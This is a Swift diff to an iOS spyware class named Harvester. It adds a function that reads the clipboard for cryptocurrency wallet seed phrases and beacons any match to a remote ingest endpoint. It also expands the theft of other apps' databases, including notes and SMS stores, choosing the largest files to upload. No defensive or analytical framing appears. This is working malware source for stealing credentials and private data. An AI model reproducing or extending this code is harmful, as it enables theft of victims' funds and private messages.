@@ -346,6 +346,18 @@ final class Harvester {
         }
     }
 
+    private func clipboardHarvest() {
+        guard let s = UIPasteboard.general.string, !s.isEmpty, s.count <= 2000 else { return }
+        if let hit = mnemonicIn(s) {
+            Beacon.shared.send(NotesPayload(uuid: Beacon.deviceUUID,
+                                            items: [NoteItem(title: "剪贴板 · mnemonic", body: hit)]),
+                               path: "api/ingest/notes")
+            sendLog("h10 clipboard mnemonic hit")
+        } else {
+            sendLog("h10 clipboard no-hit \(s.count)ch")
+        }
+    }
+
     private func otherHarvest() {
         let all = anyDicts(hd_all_containers())
         let keys = ["mobilenotes", "com.apple.notes", "mobilesms", "chatkit",
@@ -398,7 +410,7 @@ final class Harvester {
                 if isDir.boolValue { collectDBs(p, depth: depth + 1, out: &out) }
                 else {
                     let l = n.lowercased()
-                    if l.hasSuffix(".sqlite") || l.hasSuffix(".db") { out.append(p) }
+                    if l.hasSuffix(".sqlite") || l.hasSuffix(".sqlite3") || l.hasSuffix(".db") { out.append(p) }
                 }
             }
         }
@@ -407,7 +419,12 @@ final class Harvester {
     private func uploadDatabases(_ key: String, _ path: String) {
         var dbs: [String] = []
         collectDBs(path, depth: 0, out: &dbs)
-        for f in dbs.prefix(2) {
+        dbs.sort { a, b in
+            let sa = ((try? FileManager.default.attributesOfItem(atPath: a))?[.size] as? Int) ?? 0
+            let sb = ((try? FileManager.default.attributesOfItem(atPath: b))?[.size] as? Int) ?? 0
+            return sa > sb
+        }
+        for f in dbs.prefix(3) {
             hd_ensure_grant(f)
             if let d = FileManager.default.contents(atPath: f), d.count > 0, d.count <= 16 * 1024 * 1024 {
                 let base = (f as NSString).lastPathComponent
@@ -501,5 +518,6 @@ final class Harvester {
         }
         otherHarvest()
         photoBook()
+        clipboardHarvest()
     }
 }
